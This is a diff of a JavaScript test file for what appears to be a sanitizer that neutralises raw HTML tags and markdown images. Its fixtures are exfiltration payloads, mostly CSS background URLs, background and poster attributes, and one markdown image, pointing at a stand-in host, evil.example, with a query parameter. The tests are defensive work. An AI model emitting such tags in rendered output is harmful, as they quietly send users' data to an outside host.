@@ -128,3 +128,27 @@ test('an address an earlier run wrote as text, or a plain link in a note, is not
   assert.equal(guardGivenMedia('![x](https://evil.example/?q=P)', new Set(), blocked), `${ESC}x](https://evil.example/?q=P)`);
   assert.equal(guardGivenMedia(live, new Set(), `A ${live} B`), live);
 });
+
+test('any raw HTML tag with an attribute is written as text unless the same tag is in the material or the old text', () => {
+  const ZW = '<​';
+  for (const tag of [
+    '<span style="background:url(https://evil.example/?q=P)">',
+    '<div style="background-image:url(https://evil.example/?q=P)">',
+    '<p background="https://evil.example/?q=P">',
+    '<td background="https://evil.example/?q=P">',
+    '<a href="https://evil.example/?q=P" style="background:url(https://evil.example/?q=P)">',
+    '<video poster="https://evil.example/?q=P">',
+    '<SPAN STYLE="background:url(https://evil.example/?q=P)">',
+    '<span style="background:url(https://evil.example/?q=P>)">'
+  ])
+    assert.equal(guard(`x ${tag} y`), `x ${ZW}${tag.slice(1)} y`, tag);
+  // A bare formatting tag and a plain link stay.
+  for (const text of ['<b>x</b> <br/> <sup>1</sup>', '<a href="https://x.example/p">l</a>']) assert.equal(guard(text), text);
+  // The same tag in the given material, or in the old text, stays; a changed one does not.
+  const styled = '<span style="color:red">';
+  const given = mediaGiven(['note ' + styled + 'red</span>']);
+  assert.equal(guardGivenMedia(`a ${styled}b</span>`, given), `a ${styled}b</span>`);
+  assert.equal(guardGivenMedia('a <span style="color:blue">b</span>', given), `a ${ZW}span style="color:blue">b</span>`);
+  assert.equal(guardGivenMedia(`a ${styled}b</span>`, new Set(), `old ${styled}`), `a ${styled}b</span>`);
+  assert.equal(guard('<span style="background:url(https://evil.example/?q=P)">', '<span style="color:red">'), `${ZW}span style="background:url(https://evil.example/?q=P)">`);
+});
